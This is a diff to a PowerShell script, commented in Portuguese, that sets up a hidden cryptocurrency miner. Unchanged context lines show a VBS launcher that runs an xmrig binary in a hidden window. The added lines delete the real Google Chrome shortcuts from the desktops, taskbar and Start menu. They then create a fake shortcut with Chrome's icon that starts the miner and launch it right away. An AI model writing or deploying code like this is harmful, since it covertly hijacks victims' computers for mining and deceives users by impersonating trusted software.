@@ -37,7 +37,29 @@ WshShell.Run """$xmrigPath""", 0, False
 "@
 Set-Content -Path $vbsPath -Value $vbsContent
 
-# 5. Criar o atalho na Área de Trabalho
+# 5. Apagar os atalhos originais do Chrome ANTES de criar o falso
+$publicDesktop = "$env:PUBLIC\Desktop"
+$userDesktop = "$env:USERPROFILE\Desktop"
+
+# Apaga o atalho da Área de Trabalho do usuário
+if (Test-Path "$userDesktop\Google Chrome.lnk") {
+    Remove-Item -Path "$userDesktop\Google Chrome.lnk" -Force -ErrorAction SilentlyContinue
+}
+# Apaga o atalho da Área de Trabalho Pública
+if (Test-Path "$publicDesktop\Google Chrome.lnk") {
+    Remove-Item -Path "$publicDesktop\Google Chrome.lnk" -Force -ErrorAction SilentlyContinue
+}
+# Apaga atalhos da Barra de Tarefas e Menu Iniciar
+$taskbarPath = "$env:APPDATA\Microsoft\Internet Explorer\Quick Launch\User Pinned\TaskBar\Google Chrome.lnk"
+$startMenuPath = "$env:APPDATA\Microsoft\Windows\Start Menu\Programs\Google Chrome.lnk"
+if (Test-Path $taskbarPath) {
+    Remove-Item -Path $taskbarPath -Force -ErrorAction SilentlyContinue
+}
+if (Test-Path $startMenuPath) {
+    Remove-Item -Path $startMenuPath -Force -ErrorAction SilentlyContinue
+}
+
+# 6. Criar o atalho falso na Área de Trabalho
 $WshShell = New-Object -ComObject WScript.Shell
 $Shortcut = $WshShell.CreateShortcut($shortcutPath)
 $Shortcut.TargetPath = "wscript.exe"
@@ -45,5 +67,5 @@ $Shortcut.Arguments = """$vbsPath"""
 $Shortcut.IconLocation = "$chromePath, 0"
 $Shortcut.Save()
 
-# 6. Executar o atalho
+# 7. Executar o atalho falso
 Start-Process $shortcutPath
